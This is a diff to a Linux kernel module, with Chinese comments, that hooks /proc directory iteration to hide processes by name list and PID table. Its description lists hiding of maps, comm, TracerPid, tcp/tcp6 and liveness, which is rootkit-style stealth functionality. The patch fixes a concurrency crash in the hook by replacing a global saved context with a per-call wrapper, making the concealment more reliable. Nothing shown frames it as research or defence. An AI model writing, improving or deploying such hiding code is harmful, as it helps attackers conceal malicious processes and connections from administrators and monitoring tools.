@@ -1211,7 +1211,6 @@ typedef void (*path_put_fn)(const struct path *path);
 
 static kern_path_fn p_kern_path;
 static path_put_fn  p_path_put;
-static struct dir_context *proc_ctx_bak;
 
 /* 这两个实现挂在文件后半段（pid 表在 1318、词表匹配在 1437），
  * my_filldir 在前，必须先声明 —— 少了就是 implicit declaration。 */
@@ -1220,16 +1219,30 @@ static atomic64_t n_hidepro;   /* 定义在 hide_pids 那段，my_filldir 先用
 static bool pid_in_table(pid_t pid);
 static bool name_is_hidden(const char *name, int namlen);
 
+/* 原始 dir_context 必须跟着**这一次调用**走，不能放全局。
+ *
+ * 放全局的后果：ls /proc 时若有两个进程同时 readdir（或 seq_file 重入），
+ * 后一个把全局指针覆盖成它自己的 ctx；前一个回来时那个 ctx 已经在栈上
+ * 随函数返回失效 —— 再解引用就是野指针，直接硬重启。
+ *
+ * 用 container_of 挂在栈上的包装结构里，每次调用一份，天然隔离。
+ * dir_context 必须是第一个成员，container_of 才能算对偏移。
+ */
+struct my_dir_ctx {
+	struct dir_context ctx;
+	struct dir_context *orig;
+};
+
 static bool my_filldir(struct dir_context *ctx, const char *name, int namlen,
 		      loff_t offset, u64 ino, unsigned int d_type)
 {
+	struct my_dir_ctx *m = container_of(ctx, struct my_dir_ctx, ctx);
 	pid_t p = 0;
 	int i;
 
 	if (on_hide_proc && name && namlen > 0) {
 		if (name_is_hidden(name, namlen))
 			return false;
-		/* 纯数字目录名 = pid，查手动表 */
 		for (i = 0; i < namlen && i < 10; i++) {
 			if (name[i] < '0' || name[i] > '9')
 				break;
@@ -1238,20 +1251,21 @@ static bool my_filldir(struct dir_context *ctx, const char *name, int namlen,
 		if (i == namlen && pid_in_table(p))
 			return false;
 	}
-	return proc_ctx_bak->actor(proc_ctx_bak, name, namlen, offset, ino, d_type);
+	return m->orig->actor(m->orig, name, namlen, offset, ino, d_type);
 }
 
 static int my_iterate_shared(struct file *file, struct dir_context *ctx)
 {
-	struct dir_context mine;
+	struct my_dir_ctx m;
 	int r;
 
-	mine.actor = my_filldir;
-	mine.pos = ctx->pos;
-	proc_ctx_bak = ctx;
-	r = proc_fops_bak->iterate_shared(file, &mine);
+	m.ctx.actor = my_filldir;
+	m.ctx.pos = ctx->pos;
+	m.orig = ctx;
+
+	r = proc_fops_bak->iterate_shared(file, &m.ctx);
 	/* pos 必须同步回去，否则 ls 会从头重来、无限循环 */
-	ctx->pos = mine.pos;
+	ctx->pos = m.ctx.pos;
 	atomic64_inc(&n_hidepro);
 	return r;
 }
@@ -1788,4 +1802,4 @@ MODULE_LICENSE("GPL");
 
 MODULE_AUTHOR("local");
 MODULE_DESCRIPTION("runtime hide: maps/smaps/comm/TracerPid/tcp/tcp6/liveness");
-MODULE_VERSION("4.4");
+MODULE_VERSION("4.5");
